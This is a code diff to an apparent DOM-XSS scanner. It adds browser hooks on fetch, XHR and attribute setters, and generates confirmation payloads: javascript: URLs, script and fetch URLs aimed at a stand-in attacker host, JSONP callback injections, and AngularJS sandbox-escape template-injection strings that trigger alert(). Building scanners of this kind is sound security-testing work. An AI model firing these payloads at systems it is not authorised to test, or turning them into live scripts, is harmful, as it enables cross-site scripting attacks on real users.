@@ -3,7 +3,7 @@ from __future__ import annotations
 import json
 import re
 import secrets
-from urllib.parse import parse_qsl, quote, urlencode, urlsplit, urlunsplit
+from urllib.parse import parse_qsl, quote, unquote, urlencode, urlsplit, urlunsplit
 
 COMMON_NAMES = ("q", "s", "search", "query", "keyword", "term", "id", "name", "p", "page",
                 "lang", "redirect", "url", "next", "return", "returnurl", "returnto",
@@ -121,6 +121,22 @@ HOOK_JS = r"""
   wrapMethod(DOMParser.prototype, 'parseFromString', 'parseFromString', 0);
   wrapSetter(HTMLIFrameElement.prototype, 'srcdoc', 'srcdoc');
   wrapSetter(HTMLIFrameElement.prototype, 'src', 'src');
+  try { wrapSetter(HTMLFrameElement.prototype, 'src', 'src'); } catch (e) {}
+  try { wrapSetter(HTMLBaseElement.prototype, 'href', 'base.href'); } catch (e) {}
+  try {
+    const of = window.fetch;
+    if (typeof of === 'function') window.fetch = function (i) {
+      try { rec('fetch', (typeof i === 'string') ? i : (i && i.url)); } catch (e) {}
+      return of.apply(this, arguments);
+    };
+  } catch (e) {}
+  try {
+    const xo = XMLHttpRequest.prototype.open;
+    XMLHttpRequest.prototype.open = function (m, u) {
+      try { rec('xhr.open', u); } catch (e) {}
+      return xo.apply(this, arguments);
+    };
+  } catch (e) {}
   wrapSetter(HTMLScriptElement.prototype, 'src', 'src');
   wrapSetter(HTMLScriptElement.prototype, 'text', 'eval');
   wrapSetter(HTMLScriptElement.prototype, 'textContent', 'eval');
@@ -141,6 +157,18 @@ HOOK_JS = r"""
           rec(ln === 'srcdoc' ? 'srcdoc' : 'setAttribute:' + (ln === 'xlink:href' ? 'href' : ln), v);
       } catch (e) {}
       return sa.apply(this, arguments);
+    };
+  } catch (e) {}
+  try {
+    const sn = Element.prototype.setAttributeNS;
+    Element.prototype.setAttributeNS = function (ns, n, v) {
+      try {
+        const ln = String(n || '').toLowerCase().replace(/^xlink:/, '');
+        if (ln.slice(0, 2) === 'on') rec('setAttribute:on', v);
+        else if (['href', 'src', 'action', 'formaction', 'data'].indexOf(ln) >= 0)
+          rec('setAttribute:' + ln, v);
+      } catch (e) {}
+      return sn.apply(this, arguments);
     };
   } catch (e) {}
   try {
@@ -203,6 +231,9 @@ def new_prefix():
 
 def hook_script(prefix):
     return HOOK_JS.replace("__PFX__", json.dumps(prefix))
+
+
+WHOLE_HEAD = 40
 
 
 class Plan:
@@ -273,7 +304,20 @@ class Plan:
                   for k in self.hash_names]
             frag = head + "&" + "&".join("%s=%s" % (quote(k, safe=""), frag_quote(v))
                                          for k, v in kv)
+        self.last_query = query
+        self.last_frag = frag
         return urlunsplit((self.parts.scheme, self.parts.netloc, self.parts.path, query, frag))
+
+    def whole(self, text):
+        t = unquote(text or "")
+        out = []
+        q = unquote(getattr(self, "last_query", "") or "")
+        f = unquote(getattr(self, "last_frag", "") or "")
+        if len(q) >= 12 and q[:WHOLE_HEAD] in t and ("?" + q[:WHOLE_HEAD]) not in t:
+            out.append(("s", "?"))
+        if len(f) >= 12 and f[:WHOLE_HEAD] in t and ("#" + f[:WHOLE_HEAD]) not in t:
+            out.append(("h", "#"))
+        return out
 
     def which(self, text):
         t = text or ""
@@ -320,11 +364,22 @@ def msg_origins(url, hints=None):
 
 
 ATTACKER = "https://xpars-origin.invalid"
+ATTACKER_HOST = "xpars-origin.invalid"
+ATTACKER_JS_RE = re.compile(r"^https?://(?:[^/?#]*[.@])?xpars-origin\.invalid/"
+                            r"([A-Za-z0-9]{6,40})(?:\.js|\.html|/[^?#]*)?(?:[?#]|$)")
+SCRIPT_URL_SINKS = ("src", "setAttribute:src", "setAttribute:href")
+FETCH_SINKS = ("fetch", "xhr.open")
 
 
-def attacker_page(target):
-    return ("<!doctype html><html><head><meta name=referrer content=unsafe-url></head>"
-            "<body><script>location.href=%s;</script></body></html>" % json.dumps(target))
+def attacker_js(url, rtype="script"):
+    m = ATTACKER_JS_RE.match(url or "")
+    if not m:
+        return None
+    if rtype == "script":
+        return "application/javascript", "alert(/%s/.source)" % m.group(1)
+    if rtype in ("fetch", "xhr"):
+        return "text/html", "<img src=x onerror=alert(/%s/.source)>" % m.group(1)
+    return None
 
 
 def sink_class(sink):
@@ -339,8 +394,19 @@ def exploit_payloads(sink, snippet, canary, m):
     a = "alert(/%s/.source)" % m
     cls = sink_class(sink)
     if cls == "url":
-        return ["javascript:%s" % a, "javascript:%s//" % a,
-                "data:text/javascript,%s" % a]
+        out = ["javascript:%s" % a, "javascript:%s//" % a,
+               "data:text/javascript,%s" % a]
+        h = ATTACKER_HOST
+        if sink in FETCH_SINKS:
+            return ["//%s/%s.html" % (h, m), "https://%s/%s.html" % (h, m),
+                    "/%s/%s.html" % (h, m), ".%s/%s.html?" % (h, m), "@%s/%s.html?" % (h, m)]
+        if sink == "base.href":
+            return ["//%s/%s/" % (h, m), "https://%s/%s/" % (h, m)]
+        if sink in SCRIPT_URL_SINKS:
+            out += ["//%s/%s.js" % (ATTACKER_HOST, m), "/%s/%s.js" % (ATTACKER_HOST, m),
+                    ".%s/%s.js?" % (ATTACKER_HOST, m), "@%s/%s.js?" % (ATTACKER_HOST, m),
+                    "1&callback=%s&jsonp=%s&cb=%s#" % (a, a, a)]
+        return out
     if cls == "js":
         out = [a, "';%s//" % a, '";%s//' % a, "'-%s-'" % a, '"-%s-"' % a, "-%s-" % a,
                "`-%s-`" % a]
@@ -385,6 +451,39 @@ CSTI_PAYLOADS = (
     "{{x={'y':''.constructor.prototype};x['y'].charAt=[].join;$eval('x=alert(/%s/.source)');}}",
 )
 
+NG_ESCAPES = (
+    "constructor.constructor('alert(/%s/.source)')()",
+    "a='constructor';b={};a.sub.call.call(b[a].getOwnPropertyDescriptor("
+    "b[a].getPrototypeOf(a.sub),a).value,0,'alert(/%s/.source)')()",
+    "(_=''.sub).call.call({}[$='constructor'].getOwnPropertyDescriptor("
+    "_.__proto__,$).value,0,'alert(/%s/.source)')()",
+    "'a'.constructor.prototype.charAt=''.valueOf;$eval(\"x='\\\"+(y='alert(/%s/\\\\u002esource)')"
+    "+eval(y)+\\\"'\");",
+    "'a'.constructor.prototype.charAt=[].join;$eval('x=1} } };alert(/%s/.source)//');",
+    "'a'.constructor.prototype.charAt=[].join;$eval('x=alert(/%s/.source)');",
+    "x={'y':''.constructor.prototype};x['y'].charAt=[].join;$eval('x=alert(/%s/.source)');",
+    "c=''.sub.call;b=''.sub.bind;a=''.sub.apply;c.$apply=$apply;c.$eval=b;op=$root.$$phase;"
+    "$root.$$phase=null;od=$root.$digest;$root.$digest=({}).toString;C=c.$apply(c);"
+    "$root.$$phase=op;$root.$digest=od;B=C(b,c,b);$evalAsync(\"astNode=pop();"
+    "astNode.type='UnaryExpression';astNode.operator='(window.X?void0:(window.X=true,"
+    "alert(/%s/.source)))+';astNode.argument={type:'Identifier',name:'foo'};\");"
+    "m1=B($$asyncQueue.pop().expression,null,$root);m2=B(C,null,m1);[].push.apply=m2;"
+    "a=''.sub;$eval('a(b.c)');[].push.apply=a;",
+)
+
+
+def csti_payloads(m, bare=False, wrap=("{{", "}}")):
+    if bare:
+        return [e % m for e in NG_ESCAPES]
+    out = [t % m for t in CSTI_PAYLOADS]
+    if tuple(wrap) != ("{{", "}}"):
+        out = [wrap[0] + t[2:-2] + wrap[1] for t in out]
+    for e in NG_ESCAPES:
+        p = wrap[0] + (e % m) + wrap[1]
+        if p not in out:
+            out.append(p)
+    return out
+
 
 def records(vals, console_lines):
     out = []
@@ -416,12 +515,20 @@ def hits_from(plan, recs, nav_urls, errors, target):
         sink = r.get("sink") or ""
         val = r.get("val") or ""
         cls = sink_class(sink)
-        if cls == "url" and r.get("lead", 1) != 0:
-            continue
         found = [(val.find(c), c, src) for c, src in plan.canaries.items() if c in val]
         if not found:
             continue
         found.sort()
+        if cls == "url":
+            for src in plan.whole(val):
+                k = (sink, src)
+                if k not in seen:
+                    seen.add(k)
+                    hits.append({"sink": sink, "source": src, "snippet": val,
+                                 "canary": found[0][1], "phase": r.get("ph") or "auto",
+                                 "whole": True})
+            if r.get("lead", 1) != 0:
+                continue
         groups = {}
         for pos, c, src in found:
             groups.setdefault(src[0], (pos, c, src))
@@ -439,6 +546,19 @@ def hits_from(plan, recs, nav_urls, errors, target):
             continue
         sp = urlsplit(u)
         head = (sp.netloc or "") + (sp.path or "")
+        whole = plan.whole(head)
+        if sp.netloc and sp.netloc != urlsplit(tbase).netloc and plan.which(u):
+            for kind, raw in (("h", getattr(plan, "last_frag", "")),
+                              ("s", getattr(plan, "last_query", ""))):
+                lead = unquote(raw or "").split("://", 1)[-1].lstrip("/")
+                if lead.startswith(sp.netloc) and (kind, "#" if kind == "h" else "?") not in whole:
+                    whole.append((kind, "#" if kind == "h" else "?"))
+        for src in whole:
+            k = ("location", src)
+            if k not in seen:
+                seen.add(k)
+                hits.append({"sink": "location", "source": src, "snippet": u[:200],
+                             "canary": "", "whole": True})
         for src in plan.which(head):
             k = ("location", src)
             if k in seen:
@@ -482,6 +602,9 @@ def inject_url(url, source, payload):
                            route + "?" + urlencode(pairs, quote_via=quote, safe="")))
     if kind == "h":
         return urlunsplit((parts.scheme, parts.netloc, parts.path, parts.query, payload))
+    if kind == "s":
+        return urlunsplit((parts.scheme, parts.netloc, parts.path,
+                           quote(payload, safe="/:()'!*,;=?@$~[]{}|^\\&+."), frag))
     if kind == "k":
         return urlunsplit((parts.scheme, parts.netloc, parts.path, parts.query,
                            "%s=%s" % (quote(name, safe=""), frag_quote(payload))))
